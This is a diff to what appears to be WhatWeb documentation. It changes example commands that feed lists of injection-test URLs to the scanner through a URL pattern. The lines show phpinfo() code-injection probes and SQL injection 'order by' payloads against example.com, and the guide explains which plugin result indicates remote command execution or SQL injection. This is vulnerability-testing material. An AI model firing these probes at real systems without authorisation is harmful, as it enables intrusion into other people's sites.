@@ -99,7 +99,7 @@ $ ./whatweb -a 1 example.com/vuln.php?param1=phpinfo(); example.com/vuln.php?par
 ```
 OR
 ```bash
-$ echo "example.com/vuln.php?param1=phpinfo();,example.com/vuln.php?param2=phpinfo();" | tr ',' '\n' | ./whatweb -a 1 --url-pattern example.com/%insert% --input-file /dev/stdin
+$ echo "vuln.php?param1=phpinfo();,vuln.php?param2=phpinfo();" | tr ',' '\n' | ./whatweb -a 1 --url-pattern example.com/%insert% --input-file /dev/stdin
 ```
 
 If the phpinfo() plugin is returned then the system is vulnerable to Remote Command Execution with PHP.
@@ -117,7 +117,7 @@ $ ./whatweb -a 1 "example.com/vuln.php?param1=1'order%20by%2010--" "example.com/
 ```
 OR
 ```bash
-$ echo "example.com/vuln.php?param1=1'order%20by%2010--,example.com/vuln.php?param1=1'order%20by%209--,example.com/vuln.php?param1=1'order%20by%208--,example.com/vuln.php?param1=1'order%20by%207--,example.com/vuln.php?param1=1'order%20by%206--,example.com/vuln.php?param1=1'order%20by%205--" | tr ',' '\n' | ./whatweb -a 1 --url-pattern example.com/%insert% --input-file /dev/stdin
+$ echo "vuln.php?param1=1'order%20by%2010--,vuln.php?param1=1'order%20by%209--,vuln.php?param1=1'order%20by%208--,vuln.php?param1=1'order%20by%207--,vuln.php?param1=1'order%20by%206--,vuln.php?param1=1'order%20by%205--" | tr ',' '\n' | ./whatweb -a 1 --url-pattern example.com/%insert% --input-file /dev/stdin
 ```
 
 If the mySQL-Error plugin is returned then the system is vulnerable to SQL Injection with mySQL.
